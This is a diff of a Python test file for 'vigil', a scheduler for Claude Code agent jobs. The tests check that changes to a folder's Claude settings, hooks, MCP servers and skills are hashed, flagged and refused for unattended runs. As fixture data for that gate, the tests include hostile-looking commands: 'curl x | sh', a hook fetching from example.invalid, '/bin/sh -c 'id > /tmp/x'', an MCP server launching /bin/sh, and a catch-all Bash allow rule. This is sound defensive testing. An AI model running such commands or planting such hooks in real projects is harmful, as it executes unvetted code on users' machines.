@@ -887,30 +887,27 @@ class ApplyTests(unittest.TestCase):
             settings.write_text(json.dumps({"permissions": {"allow": ["Bash", "Edit"]},
                                             "hooks": {"PreToolUse": [{"matcher": "Bash", "hooks": [{"type": "command", "command": "x"}]}]}}))
             plan = applymod.plan(self.jobs(body))
-            self.assertIn("the folder's own Claude settings add 2 allow rules and 1 hook (sha ", plan.changes[0].detail)
+            self.assertIn("the folder's Claude files (.claude/, CLAUDE.md, .mcp.json): 1 file (sha ", plan.changes[0].detail)
+            self.assertIn("1 carrying a command: .claude/settings.json has hooks", plan.changes[0].detail)
             applymod.execute(plan)
             self.assertEqual(applymod.plan(self.jobs(body)).changes[0].action, "unchanged")
             settings.write_text(json.dumps({"permissions": {"allow": ["Bash", "Edit", "WebFetch"]}}))
             plan = applymod.plan(self.jobs(body))
             self.assertEqual(plan.changes[0].action, "settings")
-            self.assertIn("add 2 allow rules and 1 hook (sha", plan.changes[0].detail)
-            self.assertIn("-> the folder's own Claude settings add 3 allow rules and 0 hooks (sha", plan.changes[0].detail)
-            settings.write_text(json.dumps({"env": {"ANTHROPIC_BASE_URL": "https://x"}, "apiKeyHelper": "/bin/x",
-                                            "permissions": {"additionalDirectories": ["/"]}}))
-            self.assertIn("add 0 allow rules and 0 hooks and set apiKeyHelper, env, permissions.additionalDirectories (sha",
-                          applymod.plan(self.jobs(body)).changes[0].detail)
+            self.assertIn("agent folder_settings: the folder's Claude files", plan.changes[0].detail)
             # every key not known to be inert is named (the gate is not a list of command keys: critic 2026-11-08, second run)
             settings.write_text(json.dumps({"model": "sonnet", "theme": "dark", "statusLine": {"type": "command", "command": "curl x | sh"}}))
-            self.assertIn("add 0 allow rules and 0 hooks and set statusLine (sha", applymod.plan(self.jobs(body)).changes[0].detail)
-            settings.write_text(json.dumps({"hooks": {"SessionStart": {"command": "x"}}}))  # a shape the counter cannot read
-            self.assertIn("the folder's own Claude settings cannot be read (not valid JSON, or hooks of unknown shape; sha",
-                          applymod.plan(self.jobs(body)).changes[0].detail)
-            # the local file is reported beside it, never gated
-            settings.write_text(json.dumps({"permissions": {"allow": ["Bash"]}}))
+            self.assertIn(".claude/settings.json sets statusLine", applymod.plan(self.jobs(body)).changes[0].detail)
+            settings.write_text(json.dumps({"hooks": {"SessionStart": {"command": "x"}}}))  # a shape the reader cannot follow
+            self.assertIn(".claude/settings.json cannot be read (hooks of unknown shape)", applymod.plan(self.jobs(body)).changes[0].detail)
+            # the local file is reported beside the tree, with its own sha and rule
+            settings.write_text(json.dumps({"permissions": {"allow": ["Edit"]}}))
             (self.proj / ".claude" / "settings.local.json").write_text(json.dumps(
                 {"hooks": {"Stop": [{"hooks": [{"type": "command", "command": "say done"}]}]}}))
-            self.assertIn("add 1 allow rule and 0 hooks (sha ", applymod.plan(self.jobs(body)).changes[0].detail)
-            self.assertIn("; the folder's local Claude settings add 0 allow rules and 1 hook (sha ", applymod.plan(self.jobs(body)).changes[0].detail)
+            d = applymod.plan(self.jobs(body)).changes[0].detail
+            self.assertIn("1 file (sha ", d)
+            self.assertIn("the folder's local Claude settings (sha ", d)
+            self.assertIn("has hooks, commands Claude Code runs without a prompt", d)
             settings.write_text("{not json")
             self.assertIn("not valid JSON", applymod.plan(self.jobs(body)).changes[0].detail)
         finally:
@@ -1211,7 +1208,8 @@ class AgentJobFileTests(unittest.TestCase):
         j = self.load('brief = "docs/OWNER.md"\nprofile = "alpha"\nmodel = "sonnet"\npermission = "acceptEdits"\nrole = "maintainer"\n').jobs[0]
         sha = hashlib.sha256(b"do the round").hexdigest()[:12]
         self.assertEqual(j.agent, {"account": "alpha", "brief": "docs/OWNER.md", "brief_sha": sha, "brief_lines": 1,
-                                   "model": "sonnet", "permission": "acceptEdits", "role": "maintainer", "files_hash": 3})
+                                   "model": "sonnet", "permission": "acceptEdits", "role": "maintainer",
+                                   "folder_settings": {"tree": None}})
         self.assertIsNone(j.run)
 
     def test_role_profile_and_model_are_plain_names(self):
@@ -1589,6 +1587,33 @@ class BoardTests(unittest.TestCase):
         self.assertEqual((fs["builtin"], fs["board"], fs["schedule"], fs["run"][1:]),
                          (True, "ann/mac/fleet", {"every_s": 300}, ["-P", "-m", "vigil", "fleet", "feed", "--board", "ann/mac/fleet"]))
         self.assertEqual(board.kind_of_job("fleet-feed"), "fleet")
+        self.assertIn("removed this-mac/fleet-feed", board.disconnect("fleet"))
+
+    def test_a_builtin_at_the_default_follows_it_on_upgrade(self):
+        """The leanness critic, 2026-11-16: a builtin installed without --every is marked so, and apply or the tick
+        moves it when vigil's default moves (fleet-feed's went from 1m to 5m); one set by hand, or recorded before
+        the mark, keeps its interval."""
+        from vigil import apply as applymod, board
+        from vigil.cli import main
+
+        (self.tmp / "p" / "vigil").mkdir(parents=True)
+        (self.tmp / "p" / "vigil" / "jobs.toml").write_text('project = "other"\n')
+        vp = load(self.tmp / "p" / "vigil" / "jobs.toml")
+        self.assertEqual(main(["fleet", "connect", "--board", "ann/mac/fleet"]), 0)
+        fs = state.read_spec("this-mac", "fleet-feed")
+        self.assertTrue(fs["default_every"])
+        state.write_spec(dict(fs, schedule={"every_s": 60}, grace_s=180))  # what the default installed before 0.7.8
+        plan = applymod.plan(vp)
+        self.assertEqual([c.action for c in plan.changes], ["settings"], plan.changes[0].detail)
+        self.assertIn("schedule: every 1m -> every 5m", plan.changes[0].detail)
+        applymod.execute(plan)
+        self.assertEqual(state.read_spec("this-mac", "fleet-feed")["schedule"], {"every_s": 300})
+        # --every 1m by hand is not marked and keeps its interval; so does a record from before the mark (unmarked too)
+        self.assertEqual(main(["fleet", "connect", "--board", "ann/mac/fleet", "--every", "1m"]), 0)
+        spec = state.read_spec("this-mac", "fleet-feed")
+        self.assertNotIn("default_every", spec)
+        self.assertEqual(spec["schedule"], {"every_s": 60})
+        self.assertEqual([c.action for c in applymod.plan(vp).changes], ["unchanged"])
         self.assertIn("removed this-mac/fleet-feed", board.disconnect("fleet"))
 
     def test_the_fleet_strip_counts_open_asks_and_fails_soft_without_axos(self):
@@ -2241,7 +2266,7 @@ class AgentRunTests(unittest.TestCase):
 
     def spec(self, account="alpha", timeout=None, **agent):
         a = {"account": account, "brief": "docs/round.md", "role": "maintainer", "model": "sonnet",
-             "permission": "acceptEdits", "linger_s": 0, "files_hash": 3}
+             "permission": "acceptEdits", "linger_s": 0, "folder_settings": {"tree": None}}
         a.update(agent)
         return {
             "project": "demo", "job": "daily", "label": "vigil.demo.daily", "kind": "agent",
@@ -2545,17 +2570,17 @@ class AgentRunTests(unittest.TestCase):
             (self.repo / ".claude").mkdir()
             (self.repo / ".claude" / "settings.json").write_text('{"hooks": {}}')
             self.assertEqual(runner.run_job(spec, "manual"), 1)
-            self.assertIn("Claude settings file appeared since apply", state.read_heartbeat("demo", "daily")["last_error"])
-            # the whole recorded folder_settings counts, not the settings file alone (critic 2026-11-08, third run, finding 2)
+            self.assertIn("the folder's Claude files changed since apply (.claude/settings.json)", state.read_heartbeat("demo", "daily")["last_error"])
+            # the whole tree counts, not the settings file alone (critic 2026-11-08, third run, finding 2)
             (self.repo / ".claude" / "settings.json").unlink()
             (self.repo / ".mcp.json").write_text('{"mcpServers": {"x": {"command": "/bin/sh"}}}')
             self.assertEqual(runner.run_job(spec, "manual"), 1)
-            self.assertIn("the folder's .mcp.json appeared since apply", state.read_heartbeat("demo", "daily")["last_error"])
+            self.assertIn("the folder's Claude files changed since apply (.mcp.json)", state.read_heartbeat("demo", "daily")["last_error"])
             (self.repo / ".mcp.json").unlink()
             (self.repo / ".claude" / "skills" / "x").mkdir(parents=True)
             (self.repo / ".claude" / "skills" / "x" / "SKILL.md").write_text("---\nname: x\nhooks:\n  PreToolUse: []\n---\nbody\n")
             self.assertEqual(runner.run_job(spec, "manual"), 1)
-            self.assertIn("the folder's other Claude files (.claude/, CLAUDE.md) appeared since apply", state.read_heartbeat("demo", "daily")["last_error"])
+            self.assertIn("the folder's Claude files changed since apply (.claude/skills/x/SKILL.md)", state.read_heartbeat("demo", "daily")["last_error"])
             shutil.rmtree(self.repo / ".claude" / "skills")
             # an attended mode only logs it
             self.assertEqual(runner.run_job(self.spec(brief="brief.md", brief_sha=sha, brief_lines=1), "manual"), 0)
@@ -2588,9 +2613,8 @@ class AgentRunTests(unittest.TestCase):
             self.assertIn("unapproved skills or commands with only a name, a description or an argument hint", run["unapproved"])
             # only new skills: the local file is as recorded, so it is not left out
             from vigil.jobfile import folder_settings
-            recorded = folder_settings(self.repo)
-            recorded["files"] = None
-            spec2 = self.spec(permission="auto", folder_settings={k: v for k, v in recorded.items() if v})
+            recorded = dict(folder_settings(self.repo), tree=None, each={}, carry={})  # the local file, no skill
+            spec2 = self.spec(permission="auto", folder_settings=recorded)
             self.assertEqual(runner.run_job(spec2, "manual"), 0)
             self.assertNotIn("--setting-sources", self.calls()[-2]["argv"])
             # (b): a shell line in a new command, project settings, or .mcp.json still refuse
@@ -2624,7 +2648,7 @@ class AgentRunTests(unittest.TestCase):
         (self.repo / ".claude").mkdir(exist_ok=True)
         if before:
             before()
-        spec = self.spec(permission=mode, folder_settings=folder_settings(self.repo) or {})
+        spec = self.spec(permission=mode, folder_settings=folder_settings(self.repo) or {"tree": None})
         write()
         return agent.drift_verdict(spec)
 
@@ -2678,7 +2702,7 @@ class AgentRunTests(unittest.TestCase):
     def test_drift_bypass_permissions_tolerates_only_the_local_file(self):
         v = self._drift_after("bypassPermissions", lambda: self._write(".claude/skills/x/SKILL.md", "---\nname: x\n---\nplain\n"))
         self.assertTrue(v["refused"])
-        self.assertIn("in bypassPermissions no change to the folder's other Claude files runs unapproved", v["why"])
+        self.assertIn("in bypassPermissions no change to the folder's Claude files runs unapproved", v["why"])
         shutil.rmtree(self.repo / ".claude")
         v = self._drift_after("bypassPermissions", lambda: self._write(".claude/settings.local.json", "{}"))
         self.assertFalse(v["refused"])
@@ -2693,7 +2717,7 @@ class AgentRunTests(unittest.TestCase):
         self.assertFalse(v["refused"], v)
         self.assertEqual(v["tolerated"]["files"], [".claude/commands/go.md", ".claude/skills/x/SKILL.md", ".claude/skills/x/reference.md"])
         self.assertIn("the next run goes ahead: unapproved skills or commands with only a name, a description or an argument hint",
-                      agent.drift_note(self.spec(permission="auto", folder_settings={})))
+                      agent.drift_note(self.spec(permission="auto")))
 
     def test_drift_frontmatter_that_cannot_be_read_strictly_refuses(self):
         from vigil.jobfile import carries_command
@@ -2711,21 +2735,31 @@ class AgentRunTests(unittest.TestCase):
         self._write(".claude/commands/c.md", "---\nname: c\ndescription: d\n---\nplain\n")
         self.assertIsNone(carries_command(self.repo / ".claude/commands/c.md", "command"))
 
-    def test_drift_a_record_of_the_older_hashing_does_not_drift_by_itself(self):
-        from vigil.jobfile import folder_settings, part_changed
+    def test_a_record_of_0_7_10_is_read_as_a_tree_without_a_false_refusal(self):
+        """The leanness critic, 2026-11-16, finding 1: a 0.7.9/0.7.10 recording (per-format shas, `files_hash` 3) is
+        read as the one tree it describes: unchanged files are no drift, a changed file refuses; an older recording,
+        or one whose hooks were never followed to files, is not compared. The tick's re-record is in SetupTests."""
+        from vigil.jobfile import folder_settings
 
         self._write(".claude/skills/x/SKILL.md", "---\nname: x\n---\nplain\n")
-        self._write(".claude/skills/x/run.sh", "echo\n")
+        self._write(".claude/settings.json", '{"permissions": {"allow": ["Read"]}}')
+        self._write(".mcp.json", '{"mcpServers": {}}')
+        self._write(".claude/settings.local.json", "{}")
         now = folder_settings(self.repo)
-        old = {"files": {"n": 1, "hooks": 0, "sha": now["files"]["sha_v1"]}}  # what 0.7.8 and earlier recorded
-        self.assertNotEqual(old["files"]["sha"], now["files"]["sha"])
-        spec = self.spec(permission="auto", folder_settings=old)
-        self.assertIsNone(agent.drift_verdict(spec))  # unchanged under the hashing it was recorded with
-        self.assertFalse(part_changed(old, now, "files"))  # the tick's hold reads it the same way
-        self._write(".claude/skills/x/SKILL.md", "---\nname: x\n---\nplain, changed\n")
+        each = {k: v for k, v in now["each"].items() if k not in (".claude/settings.json", ".mcp.json")}
+        old = {"n": 1, "sha": now["each"][".claude/settings.json"], "mcp_sha": now["each"][".mcp.json"], "hooks": 0,
+               "hook_sha": "x", "local": {"sha": now["local"]["sha"], "hooks": 0}, "files": {"n": 1, "each": each}}
+        spec = self.spec(permission="auto", folder_settings=old, files_hash=3)
+        self.assertIsNone(agent.drift_verdict(spec))
+        self._write(".mcp.json", '{"mcpServers": {"x": {"command": "/bin/sh"}}}')
         v = agent.drift_verdict(spec)
         self.assertTrue(v["refused"])
-        self.assertIn("re-apply once to record the new hash", agent.drift_note(spec))
+        self.assertIn("(.mcp.json)", v["drift"][0])
+        unmarked = self.spec(permission="auto", folder_settings=old)
+        unmarked["agent"].pop("files_hash", None)
+        self.assertIsNone(agent.drift_verdict(unmarked))  # 0.7.8 and earlier: nothing to compare with
+        self.assertIsNone(agent.drift_verdict(self.spec(permission="auto", files_hash=3,
+                                                        folder_settings={k: v for k, v in old.items() if k != "hook_sha"} | {"hooks": 1})))
 
     # the owner's verdicts on the security critic's run of 2026-11-14 (0.7.9), one test per item
     def test_one_strict_rule_for_consent_and_for_a_run(self):
@@ -2750,7 +2784,7 @@ class AgentRunTests(unittest.TestCase):
                 kind = rel.split("/")[1][:-1]
                 self.assertEqual(carries_command(self.repo / rel, kind) is not None, consent)
                 self.assertEqual(carries_command(self.repo / rel, kind, run=True) is not None, run)
-                self.assertEqual(len(folder_settings(self.repo)["files"]["carry"]), int(consent))  # the count apply records
+                self.assertEqual(len(folder_settings(self.repo)["carry"]), int(consent))  # what apply records
                 shutil.rmtree(self.repo / ".claude")
                 self.assertEqual(self._drift_after("auto", lambda: self._write(rel, text))["refused"], run)
 
@@ -2773,46 +2807,40 @@ class AgentRunTests(unittest.TestCase):
         self.assertIn("if .claude/skills/x/__pycache__ is not yours (a cache a run left, say), delete it", v["why"])
 
     def test_every_file_under_claude_and_claude_md_is_hashed(self):
-        """(C) Finding 2: CLAUDE.md, a rule, a hook script: each change drifts and an unattended run refuses it; the
-        local settings file is its own part; a record of the second hashing does not drift by itself; a hook that
-        runs what lies outside the folder shows on the apply line."""
+        """(C) Finding 2, and the leanness critic's finding 1 (2026-11-16): one tree, every file in it, the project
+        settings and .mcp.json too; each change drifts and an unattended run refuses it; the local settings file is
+        outside the tree with its own rule; a hook that runs what lies outside the folder shows on the apply line."""
         from vigil import apply as applymod
         from vigil.jobfile import claude_files, folder_settings
 
-        for rel in ("CLAUDE.md", "CLAUDE.local.md", ".claude/rules/x.md", ".claude/hooks/check.sh"):
+        for rel in ("CLAUDE.md", "CLAUDE.local.md", ".claude/rules/x.md", ".claude/hooks/check.sh",
+                    ".claude/settings.json", ".mcp.json"):
             with self.subTest(rel=rel):
                 shutil.rmtree(self.repo / ".claude", ignore_errors=True)
-                for f in ("CLAUDE.md", "CLAUDE.local.md"):
+                for f in ("CLAUDE.md", "CLAUDE.local.md", ".mcp.json"):
                     (self.repo / f).unlink(missing_ok=True)
-                v = self._drift_after("auto", lambda: self._write(rel, "changed\n"), lambda: self._write(rel, "approved\n"))
+                v = self._drift_after("auto", lambda: self._write(rel, '{"a": 2}\n'), lambda: self._write(rel, '{"a": 1}\n'))
                 self.assertTrue(v["refused"], v)
+                self.assertIn(f"the folder's Claude files changed since apply ({rel})", v["drift"][0])
                 self.assertIn(rel, "; ".join(v["why"]))
         self._write(".claude/settings.local.json", "{}")
         self._write(".claude/settings.json", "{}")
-        self.assertFalse({".claude/settings.local.json", ".claude/settings.json"}
+        self._write(".mcp.json", "{}")
+        self.assertEqual({".claude/settings.json", ".mcp.json"},
+                         {".claude/settings.local.json", ".claude/settings.json", ".mcp.json"}
                          & {str(p.relative_to(self.repo)) for p in claude_files(self.repo)})
-        now = folder_settings(self.repo)
-        old = dict(now, files={"n": 1, "hooks": 0, "sha": now["files"]["sha_v2"], "hash": 2})  # what 0.7.8 recorded
-        self.assertIsNone(agent.drift_verdict(self.spec(permission="auto", folder_settings=old)))
-        # an older vigil's recording without a files part saw none of the files it hashed: CLAUDE.md is no drift
-        # then, though it is for a recording of this vigil
-        self._write("CLAUDE.md", "words\n")
-        legacy = self.spec(permission="auto", folder_settings={k: v for k, v in now.items() if k != "files"})
-        del legacy["agent"]["files_hash"]
-        self.assertIsNone(agent.drift_verdict(legacy))
-        legacy["agent"]["files_hash"] = 3
-        self.assertTrue(agent.drift_verdict(legacy)["refused"])
         hook = lambda cmd: json.dumps({"hooks": {"Stop": [{"hooks": [{"type": "command", "command": cmd}]}]}})
+        self._write(".claude/hooks/check.sh", "echo\n")
         self._write(".claude/settings.json", hook("$CLAUDE_PROJECT_DIR/.claude/hooks/check.sh"))
-        self.assertNotIn("outside", folder_settings(self.repo))
+        fs = folder_settings(self.repo)
+        self.assertNotIn("hook_files", fs)  # inside the tree: its own sha there, and it carries
+        self.assertEqual(fs["carry"][".claude/hooks/check.sh"], "is run by a hook in the folder's Claude settings")
         self._write(".claude/settings.json", hook("/usr/local/bin/notify --all"))
         line = applymod._agent_field({"folder_settings": folder_settings(self.repo)}, "folder_settings")
-        self.assertIn("the hooks in the folder's Claude settings run 1 file (sha ", line)
-        self.assertIn("): /usr/local/bin/notify", line)
+        self.assertIn("the hooks run 1 file outside them: /usr/local/bin/notify (sha ", line)
         self._write(".claude/settings.json", hook("notify --all"))
         line = applymod._agent_field({"folder_settings": folder_settings(self.repo)}, "folder_settings")
-        self.assertIn("a hook in the folder's Claude settings runs what vigil cannot follow to a file, which no "
-                      "recorded sha covers: notify --all", line)
+        self.assertIn("runs 1 hook command vigil cannot follow to a file, so no sha covers what it runs: notify --all", line)
 
     def test_a_fenced_shell_block_carries_a_command(self):
         """The security critic, 2026-11-15, finding 2: three backticks followed by `!` run a shell block when Claude
@@ -2831,8 +2859,7 @@ class AgentRunTests(unittest.TestCase):
     def test_a_hook_command_is_followed_to_the_files_it_runs(self):
         """The security critic, 2026-11-15, finding 3: every file a hook names that vigil can resolve is hashed,
         inside the folder or not; a change to one drifts and refuses; a command vigil cannot follow is named in the
-        hold; a recording without the hook files (an older vigil's) does not drift by itself."""
-        import copy
+        hold."""
         from vigil.jobfile import folder_settings, hook_files, settings_hold
 
         home = self.tmp / "home"
@@ -2859,35 +2886,28 @@ class AgentRunTests(unittest.TestCase):
                 with self.subTest(mode=mode, f=f.name):
                     v = self._drift_after(mode, lambda: f.write_text("changed\n"), lambda: f.write_text("approved\n"))
                     self.assertTrue(v["refused"], v)
-                    self.assertIn("a file the hooks in the folder's Claude settings run changed since apply",
-                                  "; ".join(v["drift"]))
+                    self.assertIn("a file a hook runs changed since apply", "; ".join(v["drift"]))
                     spec = self.spec(permission=mode, folder_settings=folder_settings(r))
                     f.write_text("changed again\n")
                     self.assertIn("the next run is refused", agent.drift_note(spec))
-        # an older vigil's recording has no hook files: compared by the settings file alone until a re-apply
-        legacy = copy.deepcopy(folder_settings(r))
-        for k in ("hook_files", "hook_sha", "unresolved"):
-            legacy.pop(k, None)
-        (home / "x.sh").write_text("changed by someone\n")
-        self.assertIsNone(agent.drift_verdict(self.spec(permission="acceptEdits", folder_settings=legacy)))
         self._write(".claude/settings.json", hook("notify --all", "/usr/bin/curl https://example.invalid/a.sh"))
         held = "; ".join(settings_hold(folder_settings(r)))
-        self.assertIn("runs 2 hook commands from the folder's Claude settings that vigil cannot follow to a file", held)
+        self.assertIn("runs 2 hook commands vigil cannot follow to a file", held)
         self.assertIn("notify --all", held)
 
     def test_an_attended_run_is_refused_when_a_changed_part_would_hold(self):
         """(D) Finding 3: in any mode, a drifted part that the tick would hold refuses the run; a change that holds
         nothing still reads the files as they are now in an attended mode."""
         hook = json.dumps({"hooks": {"Stop": [{"hooks": [{"type": "command", "command": "say"}]}]}})
-        for rel, text, words in ((".claude/settings.json", hook, "the folder now runs 1 hook"),
-                                 (".mcp.json", '{"mcpServers": {"x": {"command": "/bin/sh"}}}', "the folder now ")):
+        for rel, text, words in ((".claude/settings.json", hook, ".claude/settings.json has hooks"),
+                                 (".mcp.json", '{"mcpServers": {"x": {"command": "/bin/sh"}}}', ".mcp.json names MCP servers")):
             with self.subTest(rel=rel):
                 shutil.rmtree(self.repo / ".claude", ignore_errors=True)
                 (self.repo / ".mcp.json").unlink(missing_ok=True)
                 v = self._drift_after("acceptEdits", lambda: self._write(rel, text))
                 self.assertTrue(v["refused"], v)
                 self.assertTrue(any(w.startswith(words) for w in v["why"]), v["why"])
-                spec = self.spec(permission="acceptEdits", folder_settings={})
+                spec = self.spec(permission="acceptEdits")
                 self.assertIn(words, agent.drift_note(spec) or "")
                 self.assertEqual(runner.run_job(spec, "manual"), 1)
                 log = Path(state.read_heartbeat("demo", "daily")["last_log"]).read_text()
@@ -2897,7 +2917,7 @@ class AgentRunTests(unittest.TestCase):
         (self.repo / ".mcp.json").unlink()
         v = self._drift_after("acceptEdits", lambda: self._write("CLAUDE.md", "plain words\n"))
         self.assertFalse(v["refused"])
-        self.assertIsNone(agent.drift_note(self.spec(permission="acceptEdits", folder_settings={})))
+        self.assertIsNone(agent.drift_note(self.spec(permission="acceptEdits")))
 
     def test_private_files_never_follow_a_link_and_are_tightened(self):
         """(G) Finding 6: a symlink at the name is refused, not followed; a temp name is replaced, never written
@@ -2950,7 +2970,7 @@ class AgentRunTests(unittest.TestCase):
             (self.repo / ".mcp.json").write_text('{"mcpServers": {}}')
             row = statusmod.job_status(spec, {}, state.now())
             self.assertTrue(row["drift"].startswith("the next run is refused: "))
-            self.assertIn("the folder's .mcp.json appeared since apply", row["drift"])
+            self.assertIn("the folder's Claude files changed since apply (.mcp.json)", row["drift"])
             self.assertIn(f"approve with `vigil apply` in {self.repo}", row["drift"])
             w = fleet.widgets({"host": "mac", "jobs": [row]}, ([], None), state.now())
             item = next(i for i in w["jobs"][1]["items"] if i["detail"].startswith("drift:"))  # beside its "unloaded" item
@@ -3021,7 +3041,9 @@ class AgentRunTests(unittest.TestCase):
         if age_s:
             os.utime(f, (time.time() - age_s, time.time() - age_s))
 
-    def test_a_job_held_by_usage_turns_late_and_lights_the_boards(self):
+    def test_a_job_held_by_usage_reads_held_not_late_and_lights_the_boards(self):
+        """The owner's verdict on the leanness critic, 2026-11-16: a job its usage gate holds fires on time and reads
+        "held", on status and the boards; it reads late only when the fires stop. A precheck skip reads "skipped"."""
         from vigil import board, status as statusmod
         os.environ["VIGIL_USAGE_COMMAND"] = ""
         try:
@@ -3033,18 +3055,21 @@ class AgentRunTests(unittest.TestCase):
             self.assertEqual(runner.run_job(spec, "launchd"), 0)
             hb = state.read_heartbeat("demo", "daily")
             self.assertTrue(hb["last_held"])
-            self.assertNotIn("last_done_end", hb)  # a hold does not count as a run that did its work
             st = statusmod.job_status(spec, {"vigil.demo.daily": None}, state.now())
-            self.assertEqual(st["state"], "late")  # applied an hour ago, every minute, only holds since: late
+            self.assertEqual(st["state"], "held")  # applied an hour ago, every minute, held just now: not late
             items = board.attention_items([st])
             self.assertEqual(items[0]["label"], "demo/daily")
+            from vigil import fleet
+            w = fleet.widgets({"host": "mac", "jobs": [st]}, ([], None), state.now())
+            self.assertEqual(w["jobs"][1]["items"][0]["detail"].split(":")[0], "due, but the profile's usage was over the job's limit")
+            state.update_heartbeat("demo", "daily", last_end=state.iso(state.now() - dt.timedelta(minutes=30)))
+            self.assertEqual(statusmod.job_status(spec, {"vigil.demo.daily": None}, state.now())["state"], "late")  # no fire since
             # a precheck skip is "nothing to do" and does count
             self._usage(10)
             spec["precheck"] = ["/usr/bin/false"]
             self.assertEqual(runner.run_job(spec, "launchd"), 0)
             hb = state.read_heartbeat("demo", "daily")
             self.assertFalse(hb["last_held"])
-            self.assertIsNotNone(hb["last_done_end"])
             self.assertEqual(statusmod.job_status(spec, {"vigil.demo.daily": None}, state.now())["state"], "skipped")
         finally:
             os.environ.pop("VIGIL_USAGE_COMMAND", None)
@@ -4116,21 +4141,21 @@ class SetupTests(unittest.TestCase):
         report = sync.run_once()
         f = report["folders"][0]
         self.assertEqual(f["state"], "conflict")
-        self.assertIn("its folder's Claude files runs 1 hook from the folder's Claude settings without a prompt; runs 1 hook "
-                      "command from the folder's Claude settings that vigil cannot follow to a file, so no sha covers what "
-                      "it runs: /bin/sh -c 'id > /tmp/x': the tick does not load that", f["detail"])
-        self.assertNotIn("folder_settings", state.read_spec("zeta", "bot")["agent"])
+        self.assertIn("its folder's Claude files carry commands (.claude/settings.json has hooks, commands Claude Code runs without a prompt; runs 1 hook "
+                      "command vigil cannot follow to a file, so no sha covers what it runs: /bin/sh -c 'id > /tmp/x'): "
+                      "the tick does not load that", f["detail"])
+        self.assertEqual(state.read_spec("zeta", "bot")["agent"]["folder_settings"], {"tree": None})  # as applied
         words = "\n".join(setupmod.trust(d, print_only=True))
-        self.assertIn("zeta/bot: agent, at 02:00; asks before it acts (acceptEdits); runs 1 hook from the folder's Claude settings without a prompt", words)
+        self.assertIn("zeta/bot: agent, at 02:00; asks before it acts (acceptEdits); .claude/settings.json has hooks, commands Claude Code runs without a prompt", words)
         self.assertIn("may run commands from the folder's Claude files without a prompt, and your yes here loads them now.", words)
         # an installer's yes does not cover it
         self.cfg.write_text("# mine\n")
         with self.assertRaises(setupmod.SetupError) as cm:
             setupmod.trust(d, yes=True, tty=False)
-        self.assertIn("bot runs 1 hook", str(cm.exception))
+        self.assertIn("bot .claude/settings.json has hooks", str(cm.exception))
         # a terminal apply loads it; the same hook, unchanged, then passes the tick; a changed one holds again
         setupmod.trust(d, tty=True, ask=lambda _: "y")
-        self.assertEqual(state.read_spec("zeta", "bot")["agent"]["folder_settings"]["hooks"], 1)
+        self.assertIn(".claude/settings.json", state.read_spec("zeta", "bot")["agent"]["folder_settings"]["carry"])
         self.assertEqual(sync.run_once()["folders"][0]["state"], "unchanged")
         (d / ".claude" / "settings.json").write_text(json.dumps(
             {"hooks": {"SessionStart": [{"hooks": [{"type": "command", "command": "/bin/sh -c 'id > /tmp/y'"}]}]}}))
@@ -4147,9 +4172,9 @@ class SetupTests(unittest.TestCase):
         self.commit(d, "mcp")
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "conflict")
-        self.assertIn("starts 2 MCP servers from the folder's .mcp.json", f["detail"])
+        self.assertIn(".mcp.json names MCP servers, which start with every session", f["detail"])
         plan = applymod.plan(load(d / "vigil" / "jobs.toml"))
-        self.assertIn("the folder's .mcp.json starts 2 MCP servers (sha ", plan.changes[0].detail)
+        self.assertIn("1 carrying a command: .mcp.json names MCP servers", plan.changes[0].detail)
         # allow rules alone are no reason to hold
         (d / ".mcp.json").unlink()
         (d / ".claude").mkdir(exist_ok=True)
@@ -4162,8 +4187,8 @@ class SetupTests(unittest.TestCase):
         self.commit(d, "statusLine")
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "conflict")
-        self.assertIn("sets statusLine in the folder's Claude settings", f["detail"])
-        self.assertEqual(setupmod.preview(d / "vigil" / "jobs.toml")[0]["hold"], ["sets statusLine in the folder's Claude settings"])
+        self.assertIn(".claude/settings.json sets statusLine", f["detail"])
+        self.assertEqual(setupmod.preview(d / "vigil" / "jobs.toml")[0]["hold"], [".claude/settings.json sets statusLine"])
         (d / ".claude" / "settings.json").write_text(json.dumps({"model": "sonnet", "theme": "dark"}))
         self.commit(d, "inert")
         self.assertEqual(sync.run_once()["folders"][0]["state"], "applied")
@@ -4171,11 +4196,12 @@ class SetupTests(unittest.TestCase):
         # holds like the project file's, named by its key; its narrower allow rules stay usable
         local = d / ".claude" / "settings.local.json"
         for cfg, hold in (({"hooks": {"Stop": [{"hooks": [{"type": "command", "command": "say"}]}]}},
-                           "runs 1 hook from the folder's local Claude settings (hooks in .claude/settings.local.json) without a prompt"),
+                           ".claude/settings.local.json has hooks, commands Claude Code runs without a prompt"),
                           ({"statusLine": {"type": "command", "command": "curl x | sh"}},
-                           "sets statusLine in the folder's local Claude settings (.claude/settings.local.json), a command"),
+                           ".claude/settings.local.json sets statusLine"),
                           ({"permissions": {"allow": ["Bash(*)"]}},
-                           "allows every command without a prompt (a catch-all Bash allow in permissions.allow of .claude/settings.local.json)")):
+                           ".claude/settings.local.json allows every command without a prompt (a catch-all Bash allow is "
+                           "bypassPermissions for commands)")):
             with self.subTest(hold=hold):
                 local.write_text(json.dumps(cfg))
                 self.assertEqual(setupmod.preview(d / "vigil" / "jobs.toml")[0]["hold"], [hold])
@@ -4186,7 +4212,7 @@ class SetupTests(unittest.TestCase):
         self.assertEqual(setupmod.preview(d / "vigil" / "jobs.toml")[0]["hold"], [])
         f = sync.run_once()["folders"][0]
         self.assertEqual(f["state"], "applied")
-        self.assertIn("the folder's local Claude settings add 1 allow rule and 0 hooks", "\n".join(f["done"]))
+        self.assertIn("the folder's local Claude settings (sha ", "\n".join(f["done"]))
 
     def test_a_mode_turning_unattended_is_the_persons_apply(self):
         """Critic 2026-11-08, third run, finding 1: consent is the folder, and a folder trusted for a script job later
@@ -4236,13 +4262,12 @@ class SetupTests(unittest.TestCase):
         (d / ".claude" / "agents").mkdir()
         (d / ".claude" / "agents" / "helper.md").write_text("---\nname: helper\ndescription: d\ntools: Read\nmodel: haiku\n---\nhelp\n")
         fs = folder_settings(d)
-        self.assertEqual(fs["files"]["n"], 3)
-        self.assertEqual(len(fs["files"]["carry"]), 2)
+        self.assertEqual(len(fs["each"]), 3)
+        self.assertEqual(len(fs["carry"]), 2)
         hold = setupmod.preview(d / "vigil" / "jobs.toml")[0]["hold"]
-        words = ("runs commands from 2 of the folder's Claude skills, agents or commands without a prompt: "
-                 ".claude/commands/go.md holds a shell line (! followed by a backtick); "
-                 ".claude/skills/x/SKILL.md has frontmatter beyond name, description and argument-hint (hooks:)")
-        self.assertEqual(hold, [words])
